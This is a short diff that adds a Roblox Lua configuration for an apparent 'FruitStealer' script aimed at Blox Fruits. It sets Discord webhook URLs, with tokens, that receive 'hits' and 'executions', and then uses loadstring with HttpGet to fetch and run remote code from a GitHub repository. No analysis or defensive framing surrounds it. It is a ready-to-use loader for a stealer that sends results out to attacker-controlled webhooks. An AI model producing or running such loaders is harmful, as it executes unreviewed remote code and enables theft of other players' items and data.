@@ -1,0 +1,6 @@
+HitsWebhook = "https://discord.com/api/webhooks/1358728471811063808/F_VSbmE06qIEtnX4i0BFp4wvU0iNQndCl_c0GGB3vbmZ3qmZIRXHq5QxpIxkOjrzzRKF"  (webhook of the channel where the hits should be shown)
+Executions_Webhook = "https://discord.com/api/webhooks/1358728471811063808/F_VSbmE06qIEtnX4i0BFp4wvU0iNQndCl_c0GGB3vbmZ3qmZIRXHq5QxpIxkOjrzzRKF"  (webhook of the channel where the executions should be shown)
+Username = "lazaredato_pro"
+Button_Prompt = "Prompt for button"  (Any Letter, for example E)
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/UrbanDEV0/Bloxfruits-FruitStealer/refs/heads/main/lua"))()
